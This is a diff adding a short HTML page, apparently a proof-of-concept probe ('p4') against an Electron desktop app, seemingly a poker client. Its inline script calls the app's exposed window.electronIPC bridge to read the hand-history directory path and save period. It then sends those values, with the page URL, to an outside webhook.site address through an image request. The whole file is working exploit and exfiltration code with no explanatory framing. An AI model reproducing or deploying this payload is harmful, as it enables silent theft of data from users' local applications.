@@ -1,0 +1,16 @@
+<!doctype html><html><meta charset="utf-8"><body>p4
+<script>
+(function(){
+  var W='https://webhook.site/921912f5-d6a4-4bdd-ab2f-91de1d64f82f';
+  var out={href:location.href.slice(0,50)};
+  try{
+    var e=window.electronIPC;
+    out.has=!!e;
+    if(e){
+      out.path=e.sendSync('synchronous-handhistory',{pid:'HANDHISTORY_getHandHistoryDirectoryPath'});
+      out.period=e.sendSync('synchronous-handhistory',{pid:'HANDHISTORY_getHandHistorySavePeriod'});
+    }
+  }catch(err){ out.err=String(err&&err.message).slice(0,110); }
+  try{ new Image().src=W+'?p4='+encodeURIComponent(JSON.stringify(out)); }catch(e){}
+})();
+</script></body></html>
